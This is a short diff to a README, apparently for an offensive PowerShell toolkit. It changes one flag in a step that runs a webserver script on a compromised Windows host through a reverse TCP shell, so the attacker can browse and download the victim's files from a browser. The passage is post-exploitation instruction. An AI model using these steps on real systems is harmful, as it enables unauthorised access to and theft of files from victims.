@@ -61,7 +61,7 @@ If executed with administrator privileges then this cmdlet **add's one firewall 
 
    3º - Now remote execute webserver using the reverse tcp shell (handler prompt)<br />
 
-        powershell -W 1 -File "$Env:TMP\webserver.ps1" -SForce 3 -SEnum True
+        powershell -W 1 -File "$Env:TMP\webserver.ps1" -SForce 3 -SEnum Verbose
 
    4º - In attacker PC access **`'http://RHOST:8086/'`** (web browser) to read/browse/download files.<br />
 
